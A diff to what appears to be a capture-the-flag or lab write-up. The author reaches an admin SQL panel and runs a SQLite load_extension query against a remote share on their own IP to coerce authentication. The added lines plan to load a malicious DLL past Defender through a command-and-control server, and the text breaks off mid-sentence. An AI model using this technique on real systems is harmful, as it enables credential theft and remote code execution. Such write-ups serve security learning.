@@ -231,6 +231,8 @@ I am now the admin
 
 I now have access to the admin panel
 
+# Beacon as `web`
+
 ![](Pasted%20image%2020261230182353.png)
 
 This admin panel allows me to play around with SQL queries
@@ -252,4 +254,6 @@ SELECT load_extension('\\10.10.14.183\test','DllMain');
 So i coerced auth to my machine and it shows the app is running as `web` but this hash also does not crack!
 
 But this also tells me that `load_extension` is allowed here, i can use this and pull from a malicious DLL
+
+So im going to assumde defender is on, so i cannot just throw a msfvenom DLL at it, becuase of this ill spin up my adaptix ser
 
